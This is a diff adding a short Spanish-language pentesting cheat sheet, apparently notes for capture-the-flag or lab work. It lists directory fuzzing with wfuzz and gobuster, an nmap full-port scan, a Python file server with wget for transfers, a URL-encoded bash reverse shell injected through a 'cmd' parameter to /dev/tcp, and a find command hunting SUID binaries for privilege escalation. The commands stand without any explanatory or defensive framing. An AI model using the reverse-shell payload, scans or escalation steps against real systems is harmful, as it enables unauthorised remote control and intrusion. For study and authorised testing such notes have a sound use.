@@ -1,0 +1,24 @@
+Fuzzing con wfuzz:
+sudo wfuzz -c --hc 404 -w /usr/share/wordlists/dirbuster/directory-list-lowercase-2.3-medium.txt -u 'http://IP/FUZZ'
+
+Fuzzing con Gobuster:
+gobuster dir -u http://IP/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt
+
+Nmap tradicional
+nmap -p- -Pn  -sS --min-rate 5000 --open 172.17.0.2 -oX report.xml -v
+
+Abrir puerto para server
+python3 -m http.server PORT
+
+WGET
+wget http://LOCAL_IP:PORT/archivo
+
+Shell en url despues de confirmar el CSS
+?cmd=bash -c 'bash -i >%26 /dev/tcp/<IP>/<PORT> 0>%261'
+
+Decodificar en base64 desde bash
+echo "texto" | base64 -d
+
+SUID (Set User ID)
+find / -perm /4000 2>/dev/null
+
